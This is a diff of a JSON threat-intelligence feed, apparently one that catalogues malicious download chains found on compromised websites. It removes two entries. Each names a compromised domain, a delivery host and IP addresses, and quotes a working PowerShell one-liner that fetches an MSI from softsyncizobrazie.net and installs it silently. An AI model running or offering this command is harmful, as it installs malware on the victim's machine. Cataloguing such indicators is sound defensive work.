@@ -38916,43 +38916,5 @@
     ],
     "ReportId": "cmweaigu40bil0omlfmyycqdj",
     "ScannedAt": "2026-11-13T01:20:28.910000+00:00"
-  },
-  {
-    "UrlDomain": "expertlightinginc.com",
-    "DeliveryUrl": [
-      "softsyncizobrazie.net"
-    ],
-    "PayloadUrl": [
-      "http://softsyncizobrazie.net/x"
-    ],
-    "IP": [
-      "68.178.190.139"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"http://softsyncizobrazie[.]net/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "http://softsyncizobrazie.net/x"
-    ],
-    "ReportId": "cmwea9wm70b9q0oml4v5kca0d",
-    "ScannedAt": "2026-11-13T01:13:49.446000+00:00"
-  },
-  {
-    "UrlDomain": "467media.com",
-    "DeliveryUrl": [
-      "softsyncizobrazie.net"
-    ],
-    "PayloadUrl": [
-      "http://softsyncizobrazie.net/x"
-    ],
-    "IP": [
-      "107.180.2.62"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"http://softsyncizobrazie[.]net/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "http://softsyncizobrazie.net/x"
-    ],
-    "ReportId": "cmwea5lgf0b6n0omlk8sgo9nq",
-    "ScannedAt": "2026-11-13T01:10:28.381000+00:00"
   }
 ]
